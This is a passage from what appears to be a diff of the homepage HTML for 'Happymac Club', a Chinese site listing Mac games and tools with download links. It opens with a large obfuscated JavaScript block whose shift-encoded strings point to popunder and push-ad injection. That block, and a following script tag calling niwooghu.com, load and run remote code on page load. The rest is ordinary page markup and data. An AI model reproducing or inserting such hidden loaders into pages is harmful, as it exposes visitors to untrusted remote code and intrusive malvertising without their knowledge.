kr[e.hK](n)?n:eK[e.hK](n)?e.hM[e.CK](n):nK[e.hK](n)?e.Dk[e.CK](q[e.nj][e.Ib])[e.CK](n):q[e.nj][e.xb][e.Pk](e.iK)[e.kK](e.J,-e.U)[e.CK](n)[e.EK](e.iK)}function fK(){let n=[j[kn]][e.CK](ue[e.rb](re));return n[e.FK]((t,r)=>t&&n[e.LM](t)===r)}function uK(){return[...rK]}function en(n,t,r,f,u){let o=n[e.vM]();return f&&f!==se?o?o(t,r,f,u)[e.xj](M=>M)[e.RK](()=>en(n,t,r,f,u)):nn(t,r,f,u):o?re[o](t,r||e.Nb)[e.xj](M=>(j[kn]=o,M))[e.RK](()=>en(n,t,r,f,u)):new O((M,d)=>d())}function oK(n,t){X(e.qK);let r=e.ir,f=De(),u=e.Dk[e.CK](ne(),e.iK)[e.CK](f,e.Kb)[e.CK](L(n));return Yr(u,t)[e.xj](o=>(ge(m,r),o))[e.RK](o=>{throw Ue(m,r,u),o})}function qK(n,t){X(e.mK);let r=e.wr,f=De(),u=e.Dk[e.CK](ne(),e.iK)[e.CK](f,e.jb)[e.CK](L(n));return Qr(u,t)[e.xj](o=>(ge(m,r),o))[e.RK](o=>{throw Ue(m,r,u),o})}function nn(n,t,r,f){X(e.oK);let u=e.Ir,o=De(),M=e.Dk[e.CK](ne(),e.iK)[e.CK](o,e.OM);return Hr(M,n,t,r,f)[e.xj](d=>(ge(m,u),d))[e.RK](d=>{throw Ue(m,u,M),d})}function et(n,t,r,f){X(e.WM),wn(ne());let u=e.TK,o=Ht();return Or(o,n,t,r,f)[e.xj](M=>(ge(m,u),M))[e.RK](M=>{throw Ue(m,u,o),M})}function tn(n,t,r,f){n=KK(n),r=r?r[e.kb]():e.h;let u=r&&r!==se?uK():fK();return X(e.h[e.CK](r,e.m)[e.CK](n)),en(u,n,t,r,f)[e.xj](o=>o&&o[e.Nr]?o:e.MK(e.lb,e.wb,e.Nr,o))}var rn=e.sr,Kn=e.Dr,MK=e.Ar,dK=e.er,iK=e.tr,cK=e.yr,zK=e.Lr,aK=e.Nr,fn,un;function on(n){let t=n&&n[e.tM]&&n[e.tM][e.cM],r=n&&n[e.tM]&&n[e.tM][e.pM],f=n&&n[e.tM]&&n[e.tM][e.BM],u=n&&n[e.tM]&&n[e.tM][e.QM],o=n&&n[e.tM]&&n[e.tM][e.VM],M=n&&n[e.tM]&&n[e.tM][e.HM],d=n&&n[e.tM]&&n[e.tM][e.nM],b=n&&n[e.tM]&&n[e.tM][e.uM],p=b===m||b===F,l=e.MK();o!==rn&&o!==Kn||(r===MK?(l[e.pM]=dK,l[e.sb]=A,l[e.uM]=m,l[e.Db]=F):r===iK&&M&&(!b||p)&&(l[e.pM]=cK,l[e.HM]=M,tn(t,d,u,f)[e.xj](J=>{let E=e.MK();E[e.pM]=aK,E[e.cM]=t,E[e.HM]=M,E[e.tM]=J,qn(o,E)})[e.RK](J=>{let E=e.MK();E[e.pM]=zK,E[e.cM]=t,E[e.HM]=M,E[e.Fb]=J&&J[e.P],qn(o,E)})),l[e.pM]&&qn(o,l))}function qn(n,t){switch(t[e.VM]=n,n){case Kn:un[e.PK](t);break;case rn:default:fn[e.PK](t);break}q[e.PK](t,e.fK)}function bK(){try{fn=new zn(rn),fn[e.T](e.P,on),un=new zn(Kn),un[e.T](e.P,on)}catch(n){}q[e.T](e.P,on)}var nt=i[e.qr];function jK(n,t,r){return new O((f,u)=>{X(e.Ab);let o;if([e.d,e.i,e.Z][e.LM](A)>-e.U){o=i[e.pK](e.zM);let M=i[e.hE](n);o[e.fj]=r,o[e.Yk](M),o[e.vE](e.OE,m),o[e.vE](e.WE,Je(g(ln)));try{nt[e.JM][e.xE](o,nt)}catch(d){(i[e.BM]||i[e.PM])[e.Yk](o)}}else R(n);N(()=>(o!==void e.J&&o[e.JM][e.gk](o),Jn(t)?(X(e.aE),f()):u()))})}function mK(n,t){let r=n===e.U?sr():g(ln);return tn(r,e.v,e.v,e.v)[e.xj](f=>(f=f&&e.Nr in f?f[e.Nr]:f,f&&zr(m,f),f))[e.RK](()=>ar(m))[e.xj](f=>{f&&jK(f,n,t)})}It();function Pe(n){return Jn()?e.v:(X(e.yM),Wt(),tt(n))}function tt(n){return A===e.U&&We()&&Ie(m),Re()?(Ve(),q[wt]=tn,Yn()[e.xj](t=>{if(t&&A===e.U){let r=new q[e.Tj];r[e.Pj](e.Yr,e.Dk[e.CK](t)),r[e.rM](Er,m),In(t),r[e.fj]=()=>{let f=i[e.pK](e.zM),u=i[e.hE](r[e.Nr][e.sk](e.yj(e.kY,e.qM),o()));f[e.fj]=n;function o(){let M=e.jY[e.CK](c[e.A]()[e.IK](e.lK)[e.kK](e.V));return q[M]=q[e.Ub],M}f[e.Yk](u),(i[e.BM]||i[e.PM])[e.Yk](f),N(()=>{f!==void e.J&&(f[e.JM][e.gk](f),qe())})},r[e.xk]();return}mK(A,n)[e.xj](()=>{En([m,F],ne())})})):N(tt,e.ok)}function EK(){We()&&Ie(F),St(n=>{try{return n&&We()&&(qe(),Ie(m)),wr(),Yn(!e.J)[e.xj](t=>{Mn(n,t)})[e.RK](()=>{Mn(n)})}catch(t){return Mn(n)}})}function Mn(n,t){let r=t||g(yn);In(r);let f=i[e.pK](e.zM);f[e.Rr]=()=>{qe(),Pe()},f[e.fj]=()=>{qe()},f[e.Ek]=e.gM[e.CK](r,e.Jb)[e.CK](n?m:F),(i[e.BM]||i[e.PM])[e.Yk](f)}q[Lt]=Pe,q[Xt]=Pe,N(Pe,e.Fr),Bn(Fe,Te),Bn(ce,Ne),bK(),Zt&&A===e.U&&EK();try{$}catch(n){}})()})(ue.entries({x:"AzOxuow",r:"Bget zafuruomfuaz (TFFB)",K:"Bget zafuruomfuaz (TFFBE)",j:"Bget zafuruomfuaz (Pagnxq Fms)",k:"Uzfqdefufumx",M:"Zmfuhq",b:"Uz-Bmsq Bget",E:"azoxuow",Y:"zmfuhq",S:"bgetqd-gzuhqdemx",g:"qz",C:"rd",G:"pq",h:"",v:null,O:"e",W:"o",c:"v",p:"k",B:"b",Q:"j",V:2,H:"oxuow",n:"fagot",u:"7.0.9",z:"lrsbdajktffb",a:"lrsradymfe",X:"radQmot",J:0,U:1,d:4,Z:5,i:3,w:6,I:7,l:"g",s:"fdkFab",D:"sqfBmdqzfZapq",A:"dmzpay",e:"fuyqe",t:"ogddqzf",y:"dqmpk",L:"pmfq",N:"fxp",F:"\r\n",q:",",R:"F",m:":",o:"dmi",T:"mppQhqzfXuefqzqd",P:"yqeemsq",f:"yspn9a79sh",xr:"q5qedx1ekg5",rr:"Fawqz",Kr:"Rmhuoaz",jr:"Oazfqzf-Fkbq",kr:"fqjf/tfyx",Mr:"mbbxuomfuaz/veaz",br:"veaz",Er:"nxan",Yr:"SQF",Sr:"BAEF",gr:"TQMP",Cr:"mbbxuomfuaz/j-iii-rady-gdxqzoapqp; otmdeqf=GFR-8",Gr:"Mooqbf-Xmzsgmsq",hr:"j-mbbxuomfuaz-wqk",vr:"j-mbbxuomfuaz-fawqz",Or:"__PX_EQEEUAZ_",Wr:"lrspxbabgb",cr:"puh",pr:999999,Br:"gdx(pmfm:uymsq/sur;nmeq64,D0xSAPxtMCMNMUMMMMMMMB///kT5NMQMMMMMXMMMMMMNMMQMMMUNDMM7)",Qr:"xuzw",Vr:"efkxqetqqf",Hr:"mzazkyage",nr:"fqjf/oee",ur:"lUzpqj",zr:"nmowsdagzpUymsq",ar:"zdm8od49pds",Xr:"r",Jr:"gzwzaiz",Ur:"PQXUHQDK_VE",dr:"PQXUHQDK_OEE",Zr:"BDAJK_VE",ir:"BDAJK_OEE",wr:"BDAJK_BZS",Ir:"BDAJK_JTD",lr:"f4wp70p8osq",sr:"gwtrajlpasc",Dr:"wmtityzzu",Ar:"buzs",er:"bazs",tr:"dqcgqef",yr:"dqcgqef_mooqbfqp",Lr:"dqcgqef_rmuxqp",Nr:"dqebazeq",Fr:1e4,qr:"ogddqzfEodubf",Rr:"azqddad",mr:1e3,or:"zmh",Tr:42,Pr:36e5,fr:"geqdMsqzf",xK:"efkxq",rK:"mzpdaup",KK:"u",jK:"iuzpaie zf",kK:"exuoq",MK:function(){let e={},q=[].slice.call(arguments);for(let i=0;i<q.length-1;i+=2)e[q[i]]=q[i+1];return e},bK:"bmdeq",EK:"vauz",YK:"([^m-l0-9]+)",SK:"xqzsft",gK:"__BBG_EQEEUAZ_1_",CK:"oazomf",GK:"_rmxeq",hK:"fqef",vK:"yageqpaiz",OK:"yageqgb",WK:"fagotqzp",cK:"fagotefmdf",pK:"odqmfqQxqyqzf",BK:"^tffbe?:",QK:"^//",VK:"^/",HK:48,nK:9,uK:"0",zK:"dqyahqQhqzfXuefqzqd",aK:"up",XK:"fmdsqfUp",JK:"tqustf",UK:"iuz",dK:"pao",ZK:"paoQxqyqzf",iK:"/",wK:".tfyx",IK:"faEfduzs",lK:36,sK:"dqpgoq",DK:".",AK:"!",eK:"//vayfuzsu.zqf/mbg.btb?lazqup=",tK:"&ar=1",yK:"ymfot",LK:10,NK:"ymb",FK:"ruxfqd",qK:"dqcgqefNkOEE",RK:"omfot",mK:"dqcgqefNkBZS",oK:"dqcgqefNkJTD",TK:"BDAJK_RDMYQ",PK:"baefYqeemsq",fK:"*",xj:"ftqz",rj:57,Kj:"rdayOtmdOapq",jj:35,kj:768,Mj:1024,bj:568,Ej:360,Yj:1080,Sj:736,gj:900,Cj:864,Gj:812,hj:667,vj:800,Oj:240,Wj:300,cj:"qz-GE",pj:"qz-SN",Bj:"qz-OM",Qj:"qz-MG",Vj:"eh-EQ",Hj:"bget",nj:"xaomfuaz",uj:"eodqqz",zj:"dqhqdeq",aj:"eod",Xj:"1bj",Jj:"mnagf:nxmzw",Uj:"BTB",dj:"VE",Zj:18e5,ij:"uBtazq|uBmp|uBap",wj:"Hqdeuaz\\/[^E]+Emrmdu",Ij:"rudqraj",lj:"su",sj:"mffmotQhqzf",Dj:"oeeDgxqe",Aj:"otmdOapqMf",ej:97,tj:122,yj:function(e,q){return new z(e,q)},Lj:60,Nj:120,Fj:480,qj:180,Rj:720,mj:"sqfFuyqlazqArreqf",oj:"bab",Tj:"JYXTffbDqcgqef",Pj:"abqz",fj:"azxamp",xk:"eqzp",rk:"fab",Kk:"lazqUp",jk:"radymf",kk:"urdmyq",Mk:"iupft",bk:"abmoufk",Ek:"edo",Yk:"mbbqzpOtuxp",Sk:"omxx",gk:"dqyahqOtuxp",Ck:"B",Gk:"Z",hk:"B/Z",vk:"Z/B",Ok:"B/Z/Z",Wk:"Z/B/Z",ck:"B/Z/B/Z",pk:"Z/Z/Z/Z",Bk:"00",Qk:"000",Vk:"0000",Hk:"00000",nk:"zqie",uk:"bmsqe",zk:"iuwu",ak:"ndaieq",Xk:"huqi",Jk:"yahuq",Uk:"mdfuoxq",dk:"mdfuoxqe",Zk:"efmfuo",ik:"bmsq",wk:"uzpqj",Ik:"iqn",lk:"rxaad",sk:"dqbxmoq",Dk:"tffbe://",Ak:3571,ek:"ep",tk:"sgy",yk:"bwqk",Lk:"befduzs",Nk:"begrrujqe",Fk:"mfan",qk:"DqsQjb",Rk:"pqoapqGDUOaybazqzf",mk:"Ymft",ok:100,Tk:2147483647,Pk:"ebxuf",fk:"puebmfotQhqzf",xM:"sqfFuyq",rM:"eqfDqcgqefTqmpqd",KM:"Otdayq\\/([0-9]{1,})",jM:"OduAE\\/([0-9]{1,})",kM:"Mzpdaup",MM:"Rudqraj",bM:56,EM:"rujqp",YM:"mgfa",SM:"oazfqzf",gM:"//",CM:"/qhqzf",GM:"&",hM:"tffbe:",vM:"eturf",OM:".veaz",WM:"dqcgqefNkUrdmyq",cM:"gdx",pM:"fkbq",BM:"napk",QM:"yqftap",VM:"otmzzqx",HM:"dqcgqef_up",nM:"dqebazeqFkbq",uM:"lazqup_mpnxaow",zM:"eodubf",aM:"rb",XM:"fzqyqxQfzqygoap",JM:"bmdqzfZapq",UM:16807,dM:"mnopqrstuvwxyzabcdefghijkl",ZM:27,iM:"baeufuaz",wM:"xqrf",IM:"dustf",lM:"naffay",sM:"bauzfqdQhqzfe",DM:"uzoxgpqe",AM:".iupsqf-oax-10-eb",eM:"faXaiqdOmeq",tM:"pmfm",yM:"efmdfXampuzs",LM:"uzpqjAr",NM:"pmfmeqf",FM:"oazfqzfIuzpai",qM:"s",RM:"Mphqdf1",mM:"MMN ",oM:" ",TM:"mbbxk",PM:"paogyqzfQxqyqzf",fM:"eqxqofadFqjf",xb:"tdqr",rb:"wqke",Kb:".oee?",jb:".bzs?",kb:"faGbbqdOmeq",Mb:"hqdeuaz",bb:"eagdoqLazqUp",Eb:"paymuz",Yb:"sqzqdmfuazFuyq",Sb:"qjfdm",gb:"|",Cb:"lazqup",Gb:"dqrqddqd",hb:"fuyq_purr",vb:"rmuxqp_gdx",Ob:"rmux_fuyq",Wb:"geqd_up",cb:"ogddqzf_gdx",pb:"xmef_egooqee",Bb:"egooqee_oagzf",Qb:"geqd_msqzf",Vb:"eodqqz_iupft",Hb:"eodqqz_tqustf",nb:"fuyqlazq",ub:"rmuxqp_gdx_paymuz",zb:"dqrqddqd_paymuz",ab:"ogddqzf_gdx_paymuz",Xb:"ndaieqd_xmzs",Jb:"/5/",Ub:"paogyqzf",db:"eqxqofad",Zb:"oazfqzfPaogyqzf",ib:"tqmp",wb:200,Ib:"taef",lb:"efmfge",sb:"omxxeusz",Db:"lazqup_adusuzmx",Ab:"efmdfUzvqofEodubfOapq",eb:"ruzp",tb:"geq-odqpqzfumxe",yb:"xmzsgmsq",Lb:"geqdXmzsgmsq",Nb:"fqjf",Fb:"qddad",qb:"sqfQxqyqzfeNkFmsZmyq",Rb:"eagdeqPuh",mb:"dqxmfuhq",ob:"hmxgq",Tb:"efkxqEtqqfe",Pb:"dqx",fb:"odaeeAdusuz",xE:"uzeqdfNqradq",rE:"iuftOdqpqzfumxe",KE:"bdafafkbq",jE:"%",kE:"rudefOtuxp",ME:2e3,bE:"sqfMxxDqebazeqTqmpqde",EE:"bai",YE:"6g90tD4d4Dd1r8xzjbbl",SE:"bdqhqzfPqrmgxf",gE:"efabUyyqpumfqBdabmsmfuaz",CE:"=",GE:"anvqof",hE:"odqmfqFqjfZapq",vE:"eqfMffdungfq",OE:"pmfm-lazq-up",WE:"pmfm-paymuz",cE:"faUEAEfduzs",pE:"?pahd=fdgq",BE:"efduzsurk",QE:"pdmiUymsq",VE:"fduy",HE:"[\\d\\z]+",nE:"/4/",uE:16,zE:12,aE:"qzpUzvqofEodubfOapq",XE:"nxaow",JE:"omzhme",UE:"sqfOazfqjf",dE:"2p",ZE:"sqfUymsqPmfm",iE:"efmfge_oapq",wE:"puebxmk",IE:30,lE:5e3,sE:"oxaeqp",DE:"f",AE:"baef",eE:"tqmpqde",tE:"qddad.oay",yE:"egnefduzs",LE:"eturfEfduzs ",NE:"ruxx",FE:"pmfq:",qE:32,RE:204,mE:"' ituxq dqcgqefuzs ",oE:": ",TE:"fuyqagf",PE:256,fE:"efmfgeFqjf",xY:"qddad dqcgqef fuyqagf",rY:"qddad '",KY:8,jY:"_",kY:"paogyqzf\\n"}).reduce((e,q)=>(ue.defineProperty(e,q[0],{get:()=>typeof q[1]!="string"?q[1]:q[1].split("").map(i=>{let w=i.charCodeAt(0);return w>=65&&w<=90?v.fromCharCode((w-65+26-12)%26+65):w>=97&&w<=122?v.fromCharCode((w-97+26-12)%26+97):i}).join("")}),e),{}),window,qt,h)});})();</script><script>(function(d,z,s,c){s.src='//'+d+'/400/'+z;s.onerror=s.onload=E;function E(){c&&c();c=null}try{(document.body||document.documentElement).appendChild(s)}catch(e){E()}})('niwooghu.com',9272898,document.createElement('script'),_ptmrgo)</script>
+    <!-- Google tag (gtag.js) -->
+    <script async src="https://www.googletagmanager.com/gtag/js?id=G-TWCCXCVNT7"></script>
+    <script>
+      window.dataLayer = window.dataLayer || [];
+      function gtag(){dataLayer.push(arguments);}
+      gtag('js', new Date());
+    
+      gtag('config', 'G-TWCCXCVNT7');
+    </script>
+<script>
+  window.dataLayer = window.dataLayer || [];
+  function gtag(){dataLayer.push(arguments);}
+  gtag('js', new Date());
+
+  gtag('config', 'G-TWCCXCVNT7');
+</script>
+</head>
+
+<body>
+    <!-- 导航栏 -->
+    <nav class="nav-bar">
+        <div class="nav-container">
+            <a href="index.html" class="logo">
+                <img src="https://cdn-icons-png.flaticon.com/512/3161/3161537.png" alt="HappyMac">
+                Happymac Club
+            </a>
+            
+            <!-- 添加这个移动端专用的语言切换按钮组 -->
+            <div class="lang-switch">
+                <button class="lang-btn" data-lang="zh">中文</button>
+                <button class="lang-btn" data-lang="en">EN</button>
+            </div>
+            
+            <!-- 汉堡菜单按钮 -->
+            <div class="hamburger-menu">
+                <span></span>
+                <span></span>
+                <span></span>
+            </div>
+            
+            <ul class="nav-list">
+                <li class="nav-item">
+                    <a href="index.html" class="nav-link active" data-i18n="nav.home">首页</a>
+                </li>
+                <li class="nav-item">
+                    <a href="#games" class="nav-link" data-i18n="nav.games">游戏专区</a>
+                </li>
+                <li class="nav-item">
+                    <a href="#tools" class="nav-link" data-i18n="nav.tools">工具下载</a>
+                </li>
+                <li class="nav-item">
+                    <a href="#about" class="nav-link" data-i18n="nav.about">关于我们</a>
+                </li>
+                <!-- 桌面端语言切换按钮 -->
+                <li class="nav-item lang-switch">
+                    <button class="lang-btn" data-lang="zh">中文</button>
+                    <button class="lang-btn" data-lang="en">EN</button>
+                </li>
+            </ul>
+        </div>
+    </nav>
+
+    <div class="container">
+        <h1 class="hero-title">Happymac Club</h1>
+        <div style="text-align: center; margin-bottom: 40px;">
+            <p style="color: #666; font-size: 20px; display: inline-flex; align-items: center; margin: 0;">
+            完全免费，致力于更好更丰富的mac生态
+                <span class="eco-icon" aria-hidden="true"></span>
+        </p>
+        </div>
+        
+        <!-- 热门游戏列表 -->
+        <h2 id="games">热门游戏</h2>
+        <div id="gameList" class="list">
+            <!-- 游戏卡片占位符将由JavaScript动态生成 -->
+        </div>
+
+    <!-- 精品小游戏 -->
+    <h2 id="smallgames">精品小游戏</h2>
+    <div id="smallGameList" class="list">
+      <!-- 小游戏卡片占位符将由JavaScript动态生成 -->
+        </div>
+
+        <!-- 工具列表 -->
+        <h2 id="tools">实用工具</h2>
+        <div id="toolList" class="list">
+            <!-- 工具卡片占位符将由JavaScript动态生成 -->
+        </div>
+    </div>
+
+    <script>
+        const cloudEnvId = 'cloud1-0gys80m48da147a1';
+        const lkwgImageFileId = 'cloud://cloud1-0gys80m48da147a1.636c-cloud1-0gys80m48da147a1-1304271127/staticPages/games/lkwg/lkwg.jpg';
+        const hsjjLogoFileId = 'cloud://cloud1-0gys80m48da147a1.636c-cloud1-0gys80m48da147a1-1304271127/staticPages/games/hsjj/hsjj-logo.jpeg';
+        const xlgwyLogoFileId = 'cloud://cloud1-0gys80m48da147a1.636c-cloud1-0gys80m48da147a1-1304271127/staticPages/games/xlgwy/xlgwy-logo.jpeg';
+        const zwdzjsLogoFileId = 'cloud://cloud1-0gys80m48da147a1.636c-cloud1-0gys80m48da147a1-1304271127/staticPages/games/zwdzjs/zwdzjs-logo.jpeg';
+        
+        // 游戏数据数组 - 未来可以添加更多游戏
+        const gamesData = [
+            {
+                name: "金铲铲之战",
+                image: "https://is1-ssl.mzstatic.com/image/thumb/Purple211/v4/cb/69/8e/cb698efa-da98-ccd1-8a55-54ea8f1afdeb/AppIcon-1x_U007emarketing-0-7-0-85-220-0.png/146x0w.webp",
+                description: "腾讯精品策略对战游戏，基于LOL英雄联盟宇宙的自走棋手游。全新英雄、羁绊和装备，体验多样策略玩法。",
+                guideUrl: "games/jcc.html"
+            },
+            {
+                name: "无畏契约",
+                image: "https://sta-op.douyucdn.cn/front-publish/static-file-master/valorantIcon/valorant.a252e29bbce6bee306bc6b8d85837d27.40008.png",
+                description: "通过Start云游戏，在Mac上畅玩无畏契约。支持Intel和M系列芯片，让你的Mac秒变游戏主机。",
+                guideUrl: "games/wwqy.html"
+            },
+            {
+                name: "原神",
+                image: "https://is1-ssl.mzstatic.com/image/thumb/Purple211/v4/c8/c1/8f/c8c18fd3-4094-e975-7e8d-2b139cfd2d48/AppIcon-1x_U007epad-0-0-85-220-0.png/146x0w.webp",
+                description: "米哈游开发的开放世界冒险RPG游戏，通过PlayCover在Mac上畅玩iOS版原神，探索奇幻的提瓦特大陆。",
+                guideUrl: "games/ys.html"
+            },
+            {
+                name: "洛克王国",
+                image: "",  // 将通过云存储获取
+                description: "经典的宠物养成与对战网页游戏，通过360极速浏览器在Mac上重温儿时回忆。",
+                guideUrl: "games/lkwg.html"
+            },
+            {
+                name: "星露谷物语",
+                image: "",  // 将通过云存储获取
+                description: "由Eric Barone独立开发的农场模拟RPG游戏，在Mac上享受种植、养殖、挖矿、钓鱼和社交的乡村生活。",
+                guideUrl: "games/xlgwy.html"
+            },
+            {
+                name: "植物大战僵尸",
+                image: "",  // 将通过云存储获取
+                description: "经典塔防游戏，通过各种植物抵御成群的僵尸入侵，操作简单上手快，让您在Mac上轻松享受战略防御的乐趣。",
+                guideUrl: "games/zwdzjs.html"
+            },
+            {
+                name: "红色警戒",
+                image: "",  // 将通过云存储获取
+                description: "经典即时战略游戏，玩家可以指挥部队进行战斗，建立基地，收集资源，研发科技，体验紧张刺激的战争策略。",
+                guideUrl: "games/hsjj.html"
+            },
+            {
+                name: "4399游戏平台",
+                image: "https://pp.myapp.com/ma_icon/0/icon_196230_1744275536/256",
+                description: "中国最大的小游戏平台之一，通过360极速浏览器在Mac上畅玩数千款Flash小游戏，重温经典游戏体验。",
+                guideUrl: "games/4399.html"
+            }
+            // {
+            //     name: "CrossOver",
+            //     image: "",  // 将通过云存储获取
+            //     description: "在Mac上运行Windows软件和游戏的终极解决方案，无需安装虚拟机或双系统，轻松畅玩Windows游戏。",
+            //     guideUrl: "games/crossover.html"
+            // }
+            // 未来可以在这里添加更多游戏
+        ];
+
+    // 小游戏数据数组
+    const smallGamesData = [
+      {
+        name: "水果忍者(体感版)",
+        image: "https://src.onlinedown.net/Public/images/bigsoftimg/iosimg/simg/240000/236973_icon.jpg",
+        description: "经典的水果切割游戏体感版，使用Mac摄像头追踪手部动作，挥动手臂切割屏幕上的水果，体验独特的互动乐趣。",
+        guideUrl: "smallgames/sgrz.html"
+      }
+      // 未来可以在这里添加更多小游戏
+    ];
+
+    // 获取小游戏列表容器
+    const smallGameListElement = document.getElementById('smallGameList');
+        // 工具数据数组 - 未来可以添加更多工具
+        const toolsData = [
+            {
+                name: "Battery",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAg-qSirQYo3PW6ugUwgAg4gAg.png",
+                description: "Mac电池健康管理工具，可实时监测电池状态并控制充电上限。支持设定充放电区间、电量预警、温度监控与热保护功能，全方位延长电池寿命。提供丰富的电池参数监测，包括健康度、容量、循环次数等。",
+                subtitle: "电池充电健康管理专家",
+                detailUrl: "https://apps.apple.com/cn/app/battery-%E7%94%B5%E6%B1%A0%E5%81%A5%E5%BA%B7%E5%85%85%E7%94%B5%E4%BF%9D%E6%8A%A4%E7%AE%A1%E7%90%86/id6476085628?mt=12",
+                downloadUrl: "https://apps.apple.com/cn/app/battery-%E7%94%B5%E6%B1%A0%E5%81%A5%E5%BA%B7%E5%85%85%E7%94%B5%E4%BF%9D%E6%8A%A4%E7%AE%A1%E7%90%86/id6476085628?mt=12",
+                previewSrc: "cloud://cloud1-0gys80m48da147a1.636c-cloud1-0gys80m48da147a1-1304271127/staticPages/tools/battery-0.png"
+            },
+            {
+                name: "iFan",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAg66a7swYospfnjwcwgAQ4gAQ.png",
+                description: "可以使你控制Mac电脑的风扇转速，支持设置最大转速和手动调整单个风扇转速。原生支持Apple M系列和Intel芯片。",
+                subtitle: "强劲风力，由你控制！",
+                detailUrl: "https://www.better365.cn/h-col-195.html",
+                downloadUrl: "https://wwzl.lanzouw.com/iagVG2m3eckj",
+                previewSrc: "https://13315641.s21i.faiusr.com/2/1/ABUIABACGAAg0NG7swYonJa3oAcwwBY4iA4.jpg"
+            },
+            {
+                name: "XApp",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAg1P6xqwYoxff82gMwgAI4gAI.png",
+                description: "帮你找到应用程序的缓存、配置等文件，一键卸载，干净、零残留，清理Mac的好帮手。原生支持Apple M系列和Intel芯片。",
+                subtitle: "一键拖拽卸载App，干净无残留！",
+                detailUrl: "https://www.better365.cn/xapp.html",
+                downloadUrl: "https://apps.apple.com/cn/app/xapp-%E5%BA%94%E7%94%A8%E7%A8%8B%E5%BA%8F%E5%AE%8C%E5%85%A8%E5%8D%B8%E8%BD%BD%E6%B8%85%E7%90%86%E4%B8%93%E5%AE%B6/id6473684385?mt=12",
+                previewSrc: "https://13315641.s21i.faiusr.com/2/1/ABUIABACGAAg5uPyrAYogNec3gUwwBY4iA4.jpg"
+            },
+            {
+                name: "State",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAgzfuxqwYo7aDslAQwgAI4gAI.png",
+                description: "功能强大、实用的Mac电脑运行状态管理应用，实时监测显示CPU、内存、硬盘、温度、风扇、网络信息以及开机时间等信息。",
+                subtitle: "优秀的Mac硬件运行状态监测工具",
+                detailUrl: "https://www.better365.cn/state.html",
+                downloadUrl: "https://apps.apple.com/cn/app/state-%E7%AE%A1%E7%90%86%E7%94%B5%E8%84%91cpu-%E6%B8%A9%E5%BA%A6-%E9%A3%8E%E6%89%87-%E5%86%85%E5%AD%98-%E7%A1%AC%E7%9B%98%E8%BF%90%E8%A1%8C%E7%8A%B6%E6%80%81/id1472818562?mt=12",
+                previewSrc: "https://13315641.s21i.faiusr.com/2/1/ABUIABACGAAgqZWPrQYooNbO1wYwwBY4iA4.jpg"
+            },
+            {
+                name: "iBar",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAgh4qZmwYomIT4GTCAAjiAAg.png",
+                description: "可进行自定义隐藏及显示菜单栏图标，让菜单栏瞬间清爽整洁！支持将菜单栏图标隐藏后在聚合浮窗显示。",
+                subtitle: "隐藏菜单栏图标，瞬间清爽！",
+                detailUrl: "https://www.better365.cn/ibar.html",
+                downloadUrl: "https://apps.apple.com/cn/app/ibar-%E5%BC%BA%E5%A4%A7%E7%9A%84%E8%8F%9C%E5%8D%95%E6%A0%8F%E5%9B%BE%E6%A0%87%E7%AE%A1%E7%90%86%E5%B7%A5%E5%85%B7/id6443843900?mt=12",
+                previewSrc: "https://13315641.s21i.faiusr.com/2/1/ABUIABACGAAghNGZmwYo_8fz2wUwsCI4jBU.jpg"
+            },
+            {
+                name: "iCopy",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAg5OLGlwYorKy_ogYwgAQ4gAQ.png",
+                description: "将剪切板、快捷回复两大专注提升效率功能合一，效率倍增神器。减少90%重复输入工作，效率提升达到新高度！",
+                subtitle: "剪切板、快捷回复强强组合，无与伦比的效率倍增神器！",
+                detailUrl: "https://www.better365.cn/icopy.html",
+                downloadUrl: "https://apps.apple.com/cn/app/icopy-%E5%89%AA%E5%88%87%E6%9D%BF-%E5%BF%AB%E6%8D%B7%E5%9B%9E%E5%A4%8D%E5%B7%A5%E5%85%B7/id1638023723?mt=12",
+                previewSrc: "https://13315641.s21i.faiusr.com/2/1/ABUIABACGAAg9-LGlwYo3dT00wIwoRQ4uAw.jpg"
+            },
+            {
+                name: "FastZip",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAg5fTbhgYo5JiGtgEwgAQ4gAQ.png",
+                description: "拥有压缩、解压、预览、加密压缩、分卷压缩、固实压缩等超多功能，配备多线程压缩利器，辅以右键压缩解压便捷。",
+                subtitle: "压缩、解压、预览，样样好用！",
+                detailUrl: "https://www.better365.cn/fastzip.html",
+                downloadUrl: "https://apps.apple.com/app/apple-store/id1565629813?pt=119219825&ct=365shouyefastzip&mt=8",
+                previewSrc: "https://13315641.s21i.faiusr.com/2/1/ABUIABACGAAgyuzxhgYov7es5AQwrBU4vQw.jpg"
+            },
+            {
+                name: "超级右键",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAg4rSbiwYolMLOigcwgAI4gAI.png",
+                description: "强大的Mac右键菜单工具，新建文件、常用目录、发送/复制文件、自定义文件夹图标、拷贝路径、隐藏/显示文件等功能。",
+                subtitle: "专业，更有实力。",
+                detailUrl: "https://www.better365.cn/irightmouse.html",
+                downloadUrl: "macappstore://apps.apple.com/cn/app/%E8%B6%85%E7%BA%A7%E5%8F%B3%E9%94%AE-irightmouse/id1497428978",
+                previewSrc: "https://13315641.s21i.faiusr.com/2/1/ABUIABACGAAghIqZgQYo3uKdrQIwng846Aw.jpg"
+            },
+            {
+                name: "iShot",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAgj7ObiwYooKmt2QMwgAI4gAI.png",
+                description: "Mac截图/长截图/全屏带壳截图/贴图/标注/取色/录屏/录音/OCR/翻译，十合一工具，一个顶十个，样样皆优秀！",
+                subtitle: "一个顶十个，样样皆优秀！",
+                detailUrl: "https://www.better365.cn/ishot.html",
+                downloadUrl: "https://apps.apple.com/cn/app/ishot/id1485844094?ct=better365&mt=12",
+                previewSrc: "https://13315641.s21i.faiusr.com/2/1/ABUIABACGAAg28GnkQYo9_nr6wYwwBY4iA4.jpg"
+            },
+            {
+                name: "Better And Better",
+                image: "https://13315641.s21i.faiusr.com/4/1/ABUIABAEGAAgvcW68gUo8M_VxAEwgAE4gAE.png",
+                description: "全面提升Mac触控板、鼠标、键盘使用，数百种动作手势、绘图手势与预设、脚本、快捷键完美协作，带来无与伦比的操作体验。",
